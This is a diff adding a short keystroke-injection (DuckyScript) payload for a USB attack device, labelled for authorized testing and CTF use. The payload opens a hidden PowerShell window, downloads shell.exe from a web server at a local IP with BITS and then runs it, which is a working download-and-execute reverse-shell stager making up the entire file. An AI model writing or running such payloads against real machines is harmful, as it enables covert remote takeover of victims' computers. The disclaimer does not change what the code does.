@@ -1,0 +1,14 @@
+REM reverse_shell.dd — download and run a reverse shell via BITS + schtasks
+REM Config: edit WEBSERVER, PAYLOAD, LHOST, LPORT in the STRING below.
+REM FOR AUTHORIZED TESTING AND CTF ENVIRONMENTS ONLY.
+
+DEFAULT_DELAY 100
+JITTER 30
+
+REM Open hidden PowerShell
+GUI r
+DELAY 700
+STRING powershell -WindowStyle Hidden -NonInteractive -Command "Start-BitsTransfer -Source 'http://192.168.1.1:8000/shell.exe' -Destination \"$env:TEMP\shell.exe\";Start-Process \"$env:TEMP\shell.exe\""
+ENTER
+DELAY 3000
+LED_G
